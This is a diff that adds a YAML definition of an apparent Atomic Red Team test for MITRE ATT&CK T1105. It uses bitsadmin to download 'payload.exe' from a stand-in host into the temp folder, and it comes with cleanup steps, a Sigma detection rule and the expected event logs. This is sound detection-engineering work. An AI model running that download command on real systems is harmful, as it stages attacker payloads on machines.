@@ -1,0 +1,26 @@
+id: T1105
+name: Ingress Tool Transfer (bitsadmin)
+tactic: command_and_control
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: Ingress Tool Transfer (bitsadmin). MITRE ATT&CK T1105 - Command and Control.'
+mitre_attack:
+  tactic: Command and Control
+  tactic_id: TA0011
+  technique: Ingress Tool Transfer (bitsadmin)
+  subtechnique: null
+atomic_tests:
+- name: Ingress Tool Transfer (bitsadmin)
+  command: bitsadmin /transfer C2Download /download /priority foreground https://raw.githubusercontent.test/payload.exe %temp%\payload_bits.exe
+  cleanup: bitsadmin /cancel C2Download && del %temp%\payload_bits.exe
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Ingress Tool Transfer (bitsadmin)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\bitsadmin.exe'\n    CommandLine|contains:\
+    \ '/transfer'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Ingress Tool Transfer (bitsadmin)
+demo_output: BITS transfer job C2Download created for payload download
